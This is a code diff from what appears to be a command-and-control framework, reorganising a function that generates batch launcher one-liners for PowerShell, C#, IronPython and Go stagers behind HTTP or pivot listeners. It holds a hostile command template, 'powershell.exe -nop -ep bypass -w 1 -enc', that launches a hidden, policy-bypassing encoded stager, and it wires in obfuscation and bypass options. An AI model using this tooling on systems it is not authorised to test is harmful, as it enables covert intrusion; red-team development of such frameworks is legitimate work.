@@ -35,40 +35,9 @@ def _bat_launcher(  # noqa: PLR0913
         raise StagerGenerationException("Error in launcher command generation.")
 
     stagergen = main_menu.stagergenv2
-    launcher = ""
     # A pivot child gets the same one-liners; they stage it through the parent.
-    if listener_module == "http" or listener_module in PIVOT_LISTENER_MODULES:
-        if language == "powershell":
-            launcher = stagergen.generate_launcher(
-                listener_name=listener_name,
-                language="powershell",
-                encode=True,
-                obfuscate=obfuscate,
-                obfuscation_command=obfuscation_command,
-                bypasses=bypasses,
-            )
-        elif language in ["csharp", "ironpython"]:
-            oneliner = stagergen.generate_launcher(
-                listener_name,
-                language=language,
-                carrier=Carrier.POWERSHELL_ENC,
-                obfuscate=obfuscate,
-                obfuscation_command=obfuscation_command,
-                bypasses=bypasses,
-            )
-            launcher = (
-                f"powershell.exe -nop -ep bypass -w 1 -enc {oneliner.split('-enc ')[1]}"
-            )
-        elif language == "go":
-            launcher = stagergen.generate_go_exe_oneliner(
-                language=language,
-                obfuscate=obfuscate,
-                obfuscation_command=obfuscation_command,
-                encode=True,
-                listener_name=listener_name,
-                bypasses=bypasses,
-            )
-    elif language == "powershell":
+    http_like = listener_module == "http" or listener_module in PIVOT_LISTENER_MODULES
+    if language == "powershell":
         launcher = stagergen.generate_launcher(
             listener_name=listener_name,
             language="powershell",
@@ -77,6 +46,29 @@ def _bat_launcher(  # noqa: PLR0913
             obfuscation_command=obfuscation_command,
             bypasses=bypasses,
         )
+    elif http_like and language in ["csharp", "ironpython"]:
+        oneliner = stagergen.generate_launcher(
+            listener_name,
+            language=language,
+            carrier=Carrier.POWERSHELL_ENC,
+            obfuscate=obfuscate,
+            obfuscation_command=obfuscation_command,
+            bypasses=bypasses,
+        )
+        launcher = (
+            f"powershell.exe -nop -ep bypass -w 1 -enc {oneliner.split('-enc ')[1]}"
+        )
+    elif http_like and language == "go":
+        launcher = stagergen.generate_go_exe_oneliner(
+            language=language,
+            obfuscate=obfuscate,
+            obfuscation_command=obfuscation_command,
+            encode=True,
+            listener_name=listener_name,
+            bypasses=bypasses,
+        )
+    elif http_like:
+        launcher = ""
     else:
         raise StagerGenerationException(
             f"spawnas does not support Language={language} with a "
